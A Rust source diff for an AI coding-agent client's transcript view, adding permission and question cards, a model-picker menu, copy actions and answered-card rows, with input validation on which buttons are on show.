@@ -23,10 +23,16 @@ pub struct View {
     pub working: Option<Working>,
     /// Reduce Motion, or nothing to sweep for (`Model::working_sweeps`): every glyph still.
     pub still: bool,
-    /// The composer and what docks on it; `None`: drawn natively (a card waits, btw is open).
+    /// The composer and what docks on it; `None`: drawn natively (a card waits).
     pub foot: Option<Foot>,
     /// The task header (mockup §7); `None`: drawn natively (a sub-agent's, the editor's, a watched one's).
     pub head: Option<Head>,
+    /// The question card waiting first, over the composer (mockup §8.2).
+    pub ask: Option<AskView>,
+    /// The permission card waiting first (mockup §8.1), docked over the composer.
+    pub card: Option<CardView>,
+    /// The model chip's menu while open (mockup §8.4), over the transcript.
+    pub menu: Option<MenuView>,
 }
 
 /// One row of the stream. `id`: its entry's number (a group's: its first entry's); `born`, on a
@@ -84,6 +90,30 @@ pub enum Row {
         id: u64,
         line: String,
     },
+    /// A permission card answered or taken back (mockup §8.1): its verdict, what it asked, the
+    /// user's words with a Deny, how long after it asked. `stale`: taken back in the turn that
+    /// still runs, drawn as the card, dashed.
+    Answer {
+        id: u64,
+        verdict: Verdict,
+        icon: Icon,
+        what: String,
+        tool: String,
+        words: String,
+        message: Option<String>,
+        after: Option<String>,
+        stale: bool,
+    },
+}
+
+/// What came of a card.
+#[derive(Clone, Copy, Debug, PartialEq, Eq, Serialize)]
+#[serde(rename_all = "snake_case")]
+pub enum Verdict {
+    Allowed,
+    Denied,
+    Answered,
+    Withdrawn,
 }
 
 /// The icon a call's row shows, by what it does.
@@ -98,6 +128,8 @@ pub enum Icon {
     Agent,
     Skill,
     Tool,
+    /// A question the agent asked the user.
+    Ask,
 }
 
 /// A call's row. `words`: what it did (a command's description, else its gist's line); `code`:
@@ -251,7 +283,15 @@ pub fn view(t: &Transcript, look: &Look) -> View {
         elapsed_ms: look.now.saturating_sub(turn.since),
         tokens: turn.tokens.map(|n| format!("↓ {} tokens", crate::working::tokens(n))),
     });
-    View { revision: t.revision(), dropped: t.dropped, rows, working, still: look.still, foot: None, head: None }
+    // A card the agent took back while its turn still runs is drawn stale; at the turn's end, a row.
+    // A message sent into the turn meanwhile does not end it.
+    for row in &mut rows {
+        if let Row::Answer { id, verdict: Verdict::Withdrawn, stale, .. } = row {
+            *stale = t.turn.as_ref().is_some_and(|turn| *id >= turn.from);
+        }
+    }
+    let (revision, dropped, still) = (t.revision(), t.dropped, look.still);
+    View { revision, dropped, rows, working, still, foot: None, head: None, card: None, ask: None, menu: None }
 }
 
 fn row(item: &Item, look: &Look) -> Option<Row> {
@@ -264,6 +304,26 @@ fn row(item: &Item, look: &Look) -> Option<Row> {
             Row::Say { id, born: item.born, text: text.text().to_string(), streaming: *streaming }
         }
         Entry::Tool { .. } => Row::Call(call_row(item, look)?),
+        // A question card answered: one row, each answer in short; how many, when not all.
+        Entry::Note { note: NoteKind::Answered { answered, of }, text } => {
+            let said = note_words(text.text());
+            let words = match (answered == of, said.is_empty()) {
+                (true, _) => said,
+                (false, true) => format!("{answered} of {of} answered"),
+                (false, false) => format!("{answered} of {of} · {said}"),
+            };
+            Row::Answer {
+                id,
+                verdict: Verdict::Answered,
+                icon: Icon::Ask,
+                what: String::new(),
+                tool: String::new(),
+                words,
+                message: None,
+                after: None,
+                stale: false,
+            }
+        }
         Entry::Note { note, text } => {
             let text = note_words(text.text());
             Row::Note { id, lead: note_lead(*note, text.is_empty()), text }
@@ -271,8 +331,376 @@ fn row(item: &Item, look: &Look) -> Option<Row> {
         Entry::AutoDenied { tool, label, reason, .. } => {
             Row::Denied { id, line: clean(&denied_line(reason, tool, label)) }
         }
+        Entry::Notice(Notice::Allowed { tool, label, said }) => answer(id, Verdict::Allowed, tool, label, said, None),
+        Entry::Notice(Notice::Denied { tool, label, said, message }) => {
+            answer(id, Verdict::Denied, tool, label, said, message.as_deref())
+        }
+        Entry::Notice(Notice::Withdrawn { tool, label, said, question: false }) => {
+            answer(id, Verdict::Withdrawn, tool, label, said, None)
+        }
+        // A question taken back: its first question's words.
+        Entry::Notice(Notice::Withdrawn { said, question: true, .. }) => Row::Answer {
+            id,
+            verdict: Verdict::Withdrawn,
+            icon: Icon::Ask,
+            what: String::new(),
+            tool: String::new(),
+            words: said.request.clone(),
+            message: None,
+            after: None,
+            stale: false,
+        },
         Entry::Notice(notice) => Row::Notice { id, notice: notice.clone() },
     })
+}
+
+fn answer(id: u64, verdict: Verdict, tool: &str, label: &str, said: &transcript::Said, message: Option<&str>) -> Row {
+    Row::Answer {
+        id,
+        verdict,
+        icon: tool_icon(tool),
+        what: card_what(tool, &said.request),
+        tool: clean(tool),
+        // A command as asked, its secrets hidden as its call row's are; another tool by its call's
+        // label (`src/a.rs`), never its whole input.
+        words: match tool {
+            "Bash" | "PowerShell" => crate::secrets::hide(&said.request),
+            _ => clean(label),
+        },
+        message: message.map(clean),
+        after: said.after.map(crate::activity::clock),
+        stale: false,
+    }
+}
+
+/// A tool's icon by its name alone, for a card (no gist yet): `Bash` a shell's.
+fn tool_icon(tool: &str) -> Icon {
+    match tool {
+        "Bash" | "PowerShell" | "BashOutput" | "KillShell" => Icon::Shell,
+        "Edit" | "MultiEdit" | "Write" | "NotebookEdit" => Icon::Edit,
+        "Read" | "NotebookRead" | "LS" => Icon::Read,
+        "Grep" | "Glob" => Icon::Search,
+        "WebFetch" | "WebSearch" => Icon::Web,
+        "Task" | "Agent" => Icon::Agent,
+        "Skill" => Icon::Skill,
+        _ => Icon::Tool,
+    }
+}
+
+/// What a card asks to do, as a verb: `Run a shell command`, `Edit auth.rs`, `Use mcp__x__y`.
+fn card_what(tool: &str, request: &str) -> String {
+    let file = || {
+        let path = request.trim();
+        let name = path.rsplit('/').next().filter(|name| !name.is_empty() && !name.contains(' ')).unwrap_or("a file");
+        clean(&crate::secrets::hide(name))
+    };
+    match tool {
+        "Bash" | "PowerShell" => "Run a shell command".into(),
+        "Edit" | "MultiEdit" | "NotebookEdit" => format!("Edit {}", file()),
+        "Write" => format!("Write {}", file()),
+        "Read" | "NotebookRead" => format!("Read {}", file()),
+        "Grep" | "Glob" => "Search files".into(),
+        "WebFetch" => "Fetch a page".into(),
+        "WebSearch" => "Search the web".into(),
+        "Task" | "Agent" => "Start a sub-agent".into(),
+        "Skill" => "Use a skill".into(),
+        _ => format!("Use {}", clean(tool)),
+    }
+}
+
+/// The permission card waiting first, as the page draws it (mockup §8.1): what it will do
+/// (`what`, by its tool's `icon`), the request as lines (`lines`, a field and its value; whole
+/// once shown in full), its diff if it edits, the agent's words, why it asks, its buttons' state.
+/// A question card is not one (`None`).
+#[derive(Clone, Debug, PartialEq, Serialize)]
+pub struct CardView {
+    pub ticket: u64,
+    pub icon: Icon,
+    pub what: String,
+    pub tool: String,
+    pub lines: Vec<(String, String)>,
+    pub diff: Option<DiffCard>,
+    /// Cut and not shown in full: its length in bytes; Allow waits for Show all.
+    pub cut: Option<usize>,
+    pub expanded: bool,
+    pub claim: Option<String>,
+    pub why: Option<String>,
+    /// How many more cards wait behind it.
+    pub more: usize,
+    pub allowable: bool,
+    /// The Deny's words while the user writes them (`m`), drawn in the card.
+    pub note: Option<Draft>,
+}
+
+/// `chat`'s first card as the page draws it, `full` its whole request once shown in full (the
+/// shell keeps it), `note` the Deny's words as drawn. None while a question card is first.
+pub fn card(
+    chat: &crate::model::chat::Chat,
+    full: Option<&str>,
+    note: Option<Draft>,
+    repo: Option<&str>,
+) -> Option<CardView> {
+    let t = &chat.transcript;
+    let card = t.cards.front().filter(|card| card.ask.is_none())?;
+    let request = card.request();
+    let payload = full.filter(|_| card.expanded).unwrap_or(card.detail.text());
+    let lines = payload
+        .lines()
+        .map(|line| {
+            let (label, value) = line.split_once(": ").unwrap_or(("", line));
+            (clean(label), clean(value))
+        })
+        .collect();
+    // An edit shows its change, made from the very input Allow approves, and only when the change
+    // says all of it: a field it does not draw, or lines it cuts, and its request is drawn instead.
+    let whole = if card.cut { full.filter(|_| card.expanded) } else { Some(card.detail.text()) };
+    let input = whole.and_then(card_input).filter(|input| diff_says_all(&card.tool, input));
+    let change = input.and_then(|input| crate::diff::claude(&card.tool, &input)).filter(diff_whole);
+    let diff = change.map(|diff| diff_card(&diff, repo));
+    Some(CardView {
+        ticket: card.ticket,
+        icon: tool_icon(&card.tool),
+        what: card_what(&card.tool, &request),
+        tool: clean(&card.tool),
+        lines,
+        diff,
+        cut: (card.cut && !card.expanded).then_some(card.len),
+        expanded: card.expanded,
+        claim: Some(clean(card.claim.text())).filter(|claim| !claim.is_empty()),
+        why: why_asks(t, card),
+        more: t.cards.len() - 1,
+        allowable: card.allowable(),
+        note: note.filter(|_| chat.deny),
+    })
+}
+
+/// The question card waiting first, as the page draws it (mockup §8.2): its tabs (none with one
+/// question), the question or Review on show, its rows and the cursor. The words are the agent's
+/// and the user's: drawn, never in the state.
+#[derive(Clone, Debug, PartialEq, Serialize)]
+pub struct AskView {
+    pub ticket: u64,
+    /// Each question's name and whether it has an answer; Review is after them.
+    pub tabs: Vec<(String, bool)>,
+    pub tab: usize,
+    pub review: bool,
+    pub title: String,
+    /// `1 of 2 · pick one`, `pick any`, `2 answered`.
+    pub of: String,
+    pub multi: bool,
+    pub rows: Vec<AskRow>,
+    pub cursor: usize,
+    /// `Next`, or `Submit` on Review and on a card of one question.
+    pub submit: &'static str,
+    /// `Decline`, or `Decline all` on a card of several questions.
+    pub decline: &'static str,
+    pub hint: &'static str,
+    /// Questions answered.
+    pub answers: usize,
+    pub more: usize,
+}
+
+#[derive(Clone, Debug, PartialEq, Serialize)]
+pub struct AskRow {
+    pub label: String,
+    pub description: String,
+    /// The agent recommends it (its label's `(Recommended)`, left off).
+    pub rec: bool,
+    pub picked: bool,
+    /// "Other…": the user's words, while typed or the cursor is on it.
+    pub other: Option<Draft>,
+    /// A Review row whose question has no answer.
+    pub missing: bool,
+}
+
+/// The model chip's menu (mockup §8.4): the runner's models, the one it runs on, the one picked
+/// for the next turn, the keys' row, and when a pick takes effect.
+#[derive(Clone, Debug, PartialEq, Serialize)]
+pub struct MenuView {
+    pub rows: Vec<MenuRow>,
+    pub selected: Option<usize>,
+    pub foot: &'static str,
+}
+
+#[derive(Clone, Debug, PartialEq, Serialize)]
+pub struct MenuRow {
+    pub name: String,
+    pub on: bool,
+    pub next: bool,
+}
+
+/// `subject`'s model menu as the page draws it, while open.
+pub fn model_menu(m: &crate::model::Model, subject: &crate::talk::Subject) -> Option<MenuView> {
+    let (menu, items) = m.row_menu()?;
+    if menu.row != crate::row_menu::MenuOf::Model(subject.clone()) {
+        return None;
+    }
+    let chat = m.chat(subject)?;
+    let models = m.talk_models(subject);
+    let rows = models.iter().take(items.len()).map(|id| MenuRow {
+        name: crate::sessions::short_model(id).unwrap_or_else(|| id.clone()),
+        on: m.talk_on(subject, id),
+        next: chat.model_next.as_ref() == Some(id),
+    });
+    let foot = if chat.transcript.turn.is_some() { "From the next turn" } else { "From your next message" };
+    Some(MenuView { rows: rows.collect(), selected: menu.selected, foot })
+}
+
+/// `chat`'s first card as the page draws it, if a question card; `draft` draws the "Other…"
+/// words (keyed: the cursor on them).
+pub fn ask_view(
+    chat: &crate::model::chat::Chat,
+    draft: &dyn Fn(&crate::edit::Field, bool) -> Draft,
+) -> Option<AskView> {
+    let t = &chat.transcript;
+    let card = t.cards.front()?;
+    let form = card.ask.as_ref()?;
+    let (tab, cursor) = form.cursor;
+    let n = form.questions.len();
+    let tabs = (0..form.tabs().min(n)).map(|q| (clean(&form.name(q)), form.answered(q))).collect();
+    let review = form.review();
+    let one = n == 1;
+    let (title, of, multi, rows) = if review {
+        let rows = (0..n).map(|q| {
+            let parts: Vec<String> = form.parts(q).iter().map(|part| clean(part)).collect();
+            AskRow {
+                label: clean(&form.name(q)),
+                description: if parts.is_empty() { "no answer".into() } else { parts.join(", ") },
+                rec: false,
+                picked: false,
+                other: None,
+                missing: parts.is_empty(),
+            }
+        });
+        ("Send these answers?".to_string(), format!("{} answered", form.answers()), false, rows.collect())
+    } else {
+        let q = &form.questions[tab];
+        let pick = if q.multi { "pick any" } else { "pick one" };
+        let of = if one { pick.to_string() } else { format!("{} of {n} · {pick}", tab + 1) };
+        let mut rows: Vec<AskRow> = q
+            .options
+            .iter()
+            .enumerate()
+            .map(|(r, o)| {
+                let (label, rec) = crate::ask::shown(o.label.text());
+                AskRow {
+                    label: clean(label),
+                    description: clean(o.description.text()),
+                    rec,
+                    picked: form.picked(tab, r),
+                    other: None,
+                    missing: false,
+                }
+            })
+            .collect();
+        let field = form.other(tab);
+        let on = cursor == q.options.len();
+        let typed = field.is_some_and(|f| !f.text().is_empty());
+        rows.push(AskRow {
+            label: "Other…".into(),
+            description: "Your own words".into(),
+            rec: false,
+            picked: form.picked(tab, q.options.len()),
+            other: field.filter(|_| on || typed).map(|f| draft(f, on)),
+            missing: false,
+        });
+        (clean(q.question.text()), of, q.multi, rows)
+    };
+    let submit = if one || review { "Submit" } else { "Next" };
+    // What ↵ does next: sends (one question, Review), shows Review (the last), the next question.
+    let hint = match (review, one, multi, tab + 1 == n) {
+        (true, ..) => "↵ send",
+        (_, true, true, _) => "space pick · ↵ send · esc decline",
+        (_, true, false, _) => "1–9 pick · ↵ send · esc decline",
+        (_, _, true, true) => "space pick · ↵ review · ⇥ between · esc decline",
+        (_, _, false, true) => "1–9 pick · ↵ review · ⇥ between · esc decline",
+        (_, _, true, false) => "space pick · ↵ next · ⇥ between · esc decline",
+        _ => "1–9 pick · ↵ next · ⇥ between · esc decline",
+    };
+    Some(AskView {
+        ticket: card.ticket,
+        tabs,
+        tab,
+        review,
+        title,
+        of,
+        multi,
+        rows,
+        cursor,
+        submit,
+        decline: if one { "Decline" } else { "Decline all" },
+        hint,
+        answers: form.answers(),
+        more: t.cards.len() - 1,
+    })
+}
+
+/// A request's tool input (its `input:` line, as the runner wrote it escaped), parsed.
+fn card_input(payload: &str) -> Option<Value> {
+    let line = payload.lines().find_map(|line| line.strip_prefix("input: "))?;
+    serde_json::from_str(&crate::escape::unescaped(line)?).ok()
+}
+
+/// A tool's input the change draws whole: an edit, edits or a file written, with no field it leaves
+/// out. Not `NotebookEdit` (its cell and mode), nor one edit of several made everywhere (which?).
+fn diff_says_all(tool: &str, input: &Value) -> bool {
+    // Its words drawn as they are: a tab would be drawn as spaces, `\r` and hidden marks not at all.
+    let shown = |c: char| c == '\n' || (crate::capture::shows(c) && !matches!(c, '\u{2028}' | '\u{2029}'));
+    let plain = |value: &Value| value.as_str().is_none_or(|s| s.chars().all(shown));
+    let fields = |value: &Value| value.as_object().is_some_and(|o| o.values().all(plain));
+    if !fields(input) || !input["edits"].as_array().is_none_or(|edits| edits.iter().all(fields)) {
+        return false;
+    }
+    let only =
+        |value: &Value, keys: &[&str]| value.as_object().is_some_and(|o| o.keys().all(|k| keys.contains(&k.as_str())));
+    let edit = |value: &Value| {
+        only(value, &["old_string", "new_string"]) && value["old_string"].is_string() && value["new_string"].is_string()
+    };
+    match tool {
+        "Edit" => {
+            only(input, &["file_path", "old_string", "new_string", "replace_all"])
+                && (input["replace_all"].is_null() || input["replace_all"].is_boolean())
+        }
+        "MultiEdit" => {
+            only(input, &["file_path", "edits"])
+                && input["edits"].as_array().is_some_and(|edits| edits.iter().all(edit))
+        }
+        "Write" => only(input, &["file_path", "content"]),
+        _ => false,
+    }
+}
+
+/// Nothing of the change left out: every line and file kept, none cut short.
+fn diff_whole(diff: &crate::diff::Diff) -> bool {
+    let cut = |file: &crate::diff::File| file.more > 0 || file.lines.iter().any(|line| line.text.text().ends_with('…'));
+    diff.more_files == 0 && !diff.files.iter().any(cut)
+}
+
+/// Why the CLI asks, from what ottospace knows; none when it knows nothing: the request reaches
+/// outside the session's folders (its `blocked path`), or the user allowed the same earlier.
+fn why_asks(t: &Transcript, card: &transcript::Card) -> Option<String> {
+    let outside = card.detail.text().lines().any(|line| line.starts_with("blocked path: "));
+    // The same: the whole request, never a cut one.
+    // A tool named by a fallback (`mcp`, `tool`) is not known to be the same one.
+    let named = !matches!(card.tool.as_str(), "mcp" | "tool");
+    let whole = (!card.cut && named).then(|| card.detail.text());
+    let before = whole.is_some_and(|whole| {
+        t.items().any(|item| {
+            matches!(&item.entry, Entry::Notice(Notice::Allowed { tool, said, .. }) if *tool == card.tool && said.whole.as_deref() == Some(whole))
+        })
+    });
+    let why: Vec<&str> = [
+        outside.then_some("It reaches outside the folders the session may use"),
+        before.then_some("you allowed the same earlier in this task"),
+    ]
+    .into_iter()
+    .flatten()
+    .collect();
+    let mut said = why.join("; ");
+    if let Some(first) = said.get(..1) {
+        said = first.to_uppercase() + &said[1..];
+    }
+    (!said.is_empty()).then(|| said + ".")
 }
 
 /// A note's own words: untrusted, cleaned, on one line, after its fixed ones (`note_lead`).
@@ -393,7 +821,6 @@ pub struct Foot {
     pub bypass: bool,
     /// The mic: `Some(true)` while dictating into the composer.
     pub mic: Option<bool>,
-    pub btw: bool,
     /// Resume or Start, once the agent ended.
     pub start: Option<String>,
     /// Under the last reply: a usage limit's way on.
@@ -860,7 +1287,6 @@ pub enum Ask {
     Mic,
     /// The model's chip: its picker.
     Model,
-    Btw,
     Start,
     /// The offer line's link: `offer-restart`.
     Offer(&'static str),
@@ -879,11 +1305,32 @@ pub enum Ask {
     Unread,
     /// A header button's click, by its native id (`talk-done`, `view-terminal`, `talk-pr`).
     Head(String),
+    /// A button of permission card `ticket`, the card drawn: the shell sends its action, which
+    /// the core refuses if another card is first by then.
+    Card {
+        ticket: u64,
+        act: CardAct,
+    },
+    /// A control of question card `ticket`, the card drawn: a row, a tab, Next or Submit, Decline
+    /// all. The core refuses it if another card is first by then.
+    Question {
+        ticket: u64,
+        act: crate::ask::Act,
+    },
+    /// A row of the open model menu, as its click: `RowMenuChoose`.
+    Menu(usize),
     /// File `file`'s path in call `id`'s diff: revealed, as its click.
     DiffPath {
         id: u64,
         file: usize,
         cmd: bool,
+    },
+    /// A Copy's click on message or reply `id`, or on call `id`'s input or output, as drawn at
+    /// revision `rev`: one changed since copies nothing (a streaming reply grew).
+    Copy {
+        id: u64,
+        of: CopyOf,
+        rev: u64,
     },
     /// The transcript has a selection (⌘C copies it), or none.
     Selection(bool),
@@ -909,6 +1356,43 @@ pub enum Ask {
         p95: f32,
         max: f32,
     },
+}
+
+/// Call `id` as drawn: a row of its own, or in an open group.
+pub fn shown_call(view: &View, id: u64) -> Option<&CallRow> {
+    view.rows.iter().find_map(|row| match row {
+        Row::Call(call) if call.id == id => Some(call),
+        Row::Group { calls, open: true, .. } => calls.iter().find(|call| call.id == id),
+        _ => None,
+    })
+}
+
+/// Call `id`'s input (else its output) drawn: open, and it has it.
+fn part_shown(view: &View, id: u64, input: bool) -> bool {
+    shown_call(view, id)
+        .is_some_and(|call| call.open && if input { call.input.is_some() } else { call.output.is_some() })
+}
+
+/// What a Copy copies: a message as plain text or as written, a reply's `n`th code block (in
+/// the order its markdown lists them), a call's input or output as drawn.
+#[derive(Clone, Copy, Debug, PartialEq, Eq)]
+pub enum CopyOf {
+    Plain,
+    Markdown,
+    Code(usize),
+    Input,
+    Output,
+}
+
+/// A permission card's button (its key's): Allow (`a`), Deny (`d`), Show all (`s`), Deny with a
+/// message (`m`), and the message's ↵.
+#[derive(Clone, Copy, Debug, PartialEq, Eq)]
+pub enum CardAct {
+    Allow,
+    Deny,
+    All,
+    Note,
+    Send,
 }
 
 /// What an ask may do, and so which page is heard for it: every page tells its own reports; a
@@ -937,7 +1421,12 @@ impl Ask {
             | Ask::Moving(_)
             | Ask::Frame
             | Ask::Frames { .. } => Reach::Told,
-            Ask::Group(_) | Ask::Row(_) | Ask::Link { .. } | Ask::Picture { .. } | Ask::DiffPath { .. } => Reach::Read,
+            Ask::Group(_)
+            | Ask::Row(_)
+            | Ask::Link { .. }
+            | Ask::Picture { .. }
+            | Ask::DiffPath { .. }
+            | Ask::Copy { .. } => Reach::Read,
             Ask::Press { .. }
             | Ask::Drag(_)
             | Ask::Queue { .. }
@@ -945,13 +1434,15 @@ impl Ask {
             | Ask::Brief(_)
             | Ask::Mic
             | Ask::Model
-            | Ask::Btw
             | Ask::Start
             | Ask::Offer(_)
             | Ask::Keys
             | Ask::ImageRemove(_)
             | Ask::Unread
-            | Ask::Head(_) => Reach::Act,
+            | Ask::Head(_)
+            | Ask::Card { .. }
+            | Ask::Question { .. }
+            | Ask::Menu(_) => Reach::Act,
         }
     }
 }
@@ -981,6 +1472,12 @@ pub fn ask(message: &str, view: &View, key: &str) -> Result<Ask, String> {
             Row::Call(call) => vec![(call.id, call.born)],
             Row::Group { calls, open: true, .. } => calls.iter().map(|call| (call.id, call.born)).collect(),
             _ => Vec::new(),
+        })
+    };
+    let yours = || {
+        view.rows.iter().filter_map(|row| match row {
+            Row::You { id, born, .. } => Some((*id, *born)),
+            _ => None,
         })
     };
     let says = || {
@@ -1069,12 +1566,11 @@ pub fn ask(message: &str, view: &View, key: &str) -> Result<Ask, String> {
                 _ => Err("not the offer's".into()),
             }
         }
-        Some(kind @ ("mic" | "model" | "btw" | "start" | "unread" | "keys")) => {
+        Some(kind @ ("mic" | "model" | "start" | "unread" | "keys")) => {
             let foot = view.foot.as_ref().ok_or("no composer")?;
             let shown = match kind {
                 "mic" => foot.mic.is_some(),
                 "model" => foot.switch,
-                "btw" => foot.btw,
                 "start" => foot.start.is_some(),
                 "unread" => foot.unread.is_some(),
                 _ => foot.draft.is_some(),
@@ -1085,11 +1581,54 @@ pub fn ask(message: &str, view: &View, key: &str) -> Result<Ask, String> {
             Ok(match kind {
                 "mic" => Ask::Mic,
                 "model" => Ask::Model,
-                "btw" => Ask::Btw,
                 "start" => Ask::Start,
                 "unread" => Ask::Unread,
                 _ => Ask::Keys,
             })
+        }
+        Some("menu") => {
+            let menu = view.menu.as_ref().ok_or("no menu")?;
+            let n = value["n"].as_u64().map(|n| n as usize).filter(|n| *n < menu.rows.len());
+            Ok(Ask::Menu(n.ok_or("not a row on show")?))
+        }
+        Some("ask") => {
+            let ask = view.ask.as_ref().ok_or("no question")?;
+            if value["ticket"].as_u64() != Some(ask.ticket) {
+                return Err("not the card on show".into());
+            }
+            let n = |key: &str| value[key].as_u64().map(|n| n as usize).ok_or("no number");
+            // Only what the card shows: a row of the tab on show, a tab, its two buttons. Not
+            // "Other…" again while its words are typed: a click in them would un-pick it.
+            let typing = |row: usize| row + 1 == ask.rows.len() && ask.cursor == row && !ask.review;
+            let act = match value["do"].as_str() {
+                Some("row") if n("tab")? == ask.tab && n("row")? < ask.rows.len() && !typing(n("row")?) => {
+                    crate::ask::Act::Row { question: ask.tab, row: n("row")? }
+                }
+                Some("tab") if n("tab")? <= ask.tabs.len() && !ask.tabs.is_empty() => {
+                    crate::ask::Act::Show { tab: n("tab")? }
+                }
+                // The tab it was drawn on: a second click of Next must not send from Review.
+                Some("submit") if n("tab")? == ask.tab => crate::ask::Act::Submit,
+                Some("decline") => crate::ask::Act::Decline,
+                _ => return Err("not a control on show".into()),
+            };
+            Ok(Ask::Question { ticket: ask.ticket, act })
+        }
+        Some("card") => {
+            let card = view.card.as_ref().ok_or("no card")?;
+            if value["ticket"].as_u64() != Some(card.ticket) {
+                return Err("not the card on show".into());
+            }
+            // Only a button the card shows: Allow once allowable, Show all while cut, ↵ while writing.
+            let act = match value["do"].as_str() {
+                Some("allow") if card.allowable => CardAct::Allow,
+                Some("deny") => CardAct::Deny,
+                Some("all") if card.cut.is_some() => CardAct::All,
+                Some("note") if card.note.is_none() => CardAct::Note,
+                Some("send") if card.note.is_some() => CardAct::Send,
+                _ => return Err("not a button on show".into()),
+            };
+            Ok(Ask::Card { ticket: card.ticket, act })
         }
         Some("head") => {
             let name = value["id"].as_str().ok_or("no control")?;
@@ -1134,6 +1673,28 @@ pub fn ask(message: &str, view: &View, key: &str) -> Result<Ask, String> {
                 calls.any(|call| call.diff.as_ref().is_some_and(|d| d.files.get(file).is_some_and(|f| f.linked)));
             linked.then_some(Ask::DiffPath { id, file, cmd: value["cmd"] == true }).ok_or_else(|| "no such path".into())
         }
+        Some("copy") => {
+            let id = id()?;
+            let of = match (value["of"].as_str(), value["n"].as_u64()) {
+                (Some("plain"), _) => CopyOf::Plain,
+                (Some("md"), _) => CopyOf::Markdown,
+                (Some("code"), Some(n)) => CopyOf::Code(n as usize),
+                (Some("in"), _) => CopyOf::Input,
+                (Some("out"), _) => CopyOf::Output,
+                _ => return Err("not a copy".into()),
+            };
+            match of {
+                CopyOf::Plain | CopyOf::Markdown => drawn(says().chain(yours()).collect(), id)?,
+                CopyOf::Code(_) => drawn(says().collect(), id)?,
+                CopyOf::Input | CopyOf::Output => {
+                    drawn(calls().collect(), id)?;
+                    if !part_shown(view, id, of == CopyOf::Input) {
+                        return Err("not open".into());
+                    }
+                }
+            }
+            Ok(Ask::Copy { id, of, rev: value["rev"].as_u64().unwrap_or_default() })
+        }
         Some("selection") => Ok(Ask::Selection(value["has"] == true)),
         Some("copied") => {
             let serial = value["serial"].as_u64().ok_or("no serial")?;
@@ -1167,7 +1728,14 @@ pub fn ask(message: &str, view: &View, key: &str) -> Result<Ask, String> {
                 if let Some(talk) = name.strip_prefix("talk:") {
                     let footed = foot.is_some_and(|foot| foot_control(foot, talk));
                     let headed = head.is_some_and(|head| head_control(head, talk));
-                    return (footed || headed).then_some(());
+                    let carded = view.card.as_ref().is_some_and(|card| card_control(card, talk))
+                        || view.ask.as_ref().is_some_and(|ask| ask_control(ask, talk));
+                    return (footed || headed || carded).then_some(());
+                }
+                // The model menu's rows, as the native menu's (`row-menu:N`): a press there is its.
+                if let Some(n) = name.strip_prefix("row-menu:") {
+                    let n: usize = n.parse().ok()?;
+                    return view.menu.as_ref().filter(|menu| n < menu.rows.len()).map(|_| ());
                 }
                 if name == "dictate-mic" {
                     return foot.and_then(|foot| foot.mic).map(|_| ());
@@ -1187,9 +1755,24 @@ pub fn ask(message: &str, view: &View, key: &str) -> Result<Ask, String> {
                     });
                     return yours.any(|(of, len)| of == id && n < len).then_some(());
                 }
+                // A code block's Copy, by its reply and place: `chat-code-copy:<key>:<id>:<n>`; a
+                // call's input or output's: `chat-io-copy:<key>:<id>:in|out`.
+                let place = |rest: &str| -> Option<(u64, String)> {
+                    let (id, last) = rest.strip_prefix(key)?.strip_prefix(':')?.split_once(':')?;
+                    Some((id.parse().ok()?, last.to_string()))
+                };
+                if let Some(rest) = name.strip_prefix("chat-code-copy:") {
+                    let (id, n) = place(rest)?;
+                    return (n.parse::<usize>().is_ok() && says().any(|(of, _)| of == id)).then_some(());
+                }
+                if let Some(rest) = name.strip_prefix("chat-io-copy:") {
+                    let (id, part) = place(rest)?;
+                    return (matches!(part.as_str(), "in" | "out") && part_shown(view, id, part == "in")).then_some(());
+                }
                 let (kind, rest) = name.split_once(':')?;
                 let n: u64 = rest.strip_prefix(key)?.strip_prefix(':')?.parse().ok()?;
                 match kind {
+                    "chat-copy" | "chat-copy-md" => says().chain(yours()).any(|(s, _)| s == n).then_some(()),
                     "chat-group" => groups().any(|(g, _)| g == n).then_some(()),
                     "chat-row" => calls().any(|(c, _)| c == n).then_some(()),
                     _ => None,
@@ -1218,13 +1801,41 @@ fn rect_of(value: &Value) -> Result<[f32; 4], String> {
     Ok([at[0], at[1], at[2], at[3]])
 }
 
+/// The question card's controls, as `askEl` draws them, the native card's ids: `chat-ask:<tab>:<row>`, `chat-ask-tab:<n>`.
+fn ask_control(ask: &AskView, name: &str) -> bool {
+    let at = |prefix: &str| {
+        name.strip_prefix(prefix).map(|rest| rest.split(':').map(str::parse::<usize>).collect::<Result<Vec<_>, _>>())
+    };
+    match name {
+        "chat-ask" | "chat-ask-send" | "chat-ask-decline" => true,
+        "ask-other" => ask.rows.last().is_some_and(|row| row.other.is_some()),
+        _ => match (at("chat-ask:"), at("chat-ask-tab:")) {
+            (Some(Ok(at)), _) => matches!(at[..], [tab, row] if tab == ask.tab && row < ask.rows.len()),
+            (_, Some(Ok(at))) => matches!(at[..], [tab] if !ask.tabs.is_empty() && tab <= ask.tabs.len()),
+            _ => false,
+        },
+    }
+}
+
+/// The permission card's controls, as `cardEl` draws them.
+fn card_control(card: &CardView, name: &str) -> bool {
+    match name {
+        "chat-card" | "chat-card-payload" | "chat-allow" | "chat-deny" => true,
+        "chat-show-all" => card.cut.is_some(),
+        "chat-deny-note" => card.note.is_none(),
+        "deny-note" | "chat-deny-send" => card.note.is_some(),
+        _ => false,
+    }
+}
+
 /// A `talk:` control the page's composer draws now, by the native id after `talk:`.
 fn foot_control(foot: &Foot, name: &str) -> bool {
     let n = |prefix: &str| name.strip_prefix(prefix).and_then(|n| n.parse::<u64>().ok());
     let queue = foot.queue.as_ref();
     let brief = foot.brief.as_ref();
     match name {
-        "field" | "composer" | "caret" | "dock" => true,
+        // `chat-latest`: the page draws it while scrolled away from the newest.
+        "field" | "composer" | "caret" | "dock" | "chat-latest" => true,
         "marked" => foot.draft.as_ref().is_some_and(|draft| draft.marked.is_some()),
         "offer-restart" => foot.offer.is_some_and(|o| o.restart),
         "chat-unread" => foot.unread.is_some(),
@@ -1236,7 +1847,6 @@ fn foot_control(foot: &Foot, name: &str) -> bool {
         }
         "brief-copy" => brief.is_some_and(|b| b.open && b.state == BriefState::Ready),
         "talk-model" => foot.switch,
-        "chat-btw" => foot.btw,
         "talk-start" => foot.start.is_some(),
         "suggestion" => foot.ghost,
         _ if let Some(id) = n("queue-edit:").or_else(|| n("queue-remove:")) => {
@@ -1330,6 +1940,7 @@ mod tests {
                 Row::Note { .. } => "note",
                 Row::Notice { .. } => "notice",
                 Row::Denied { .. } => "denied",
+                Row::Answer { .. } => "answer",
             })
             .collect()
     }
@@ -1420,12 +2031,12 @@ mod tests {
     #[test]
     fn the_working_line_is_the_turns_label_and_how_long_it_ran() {
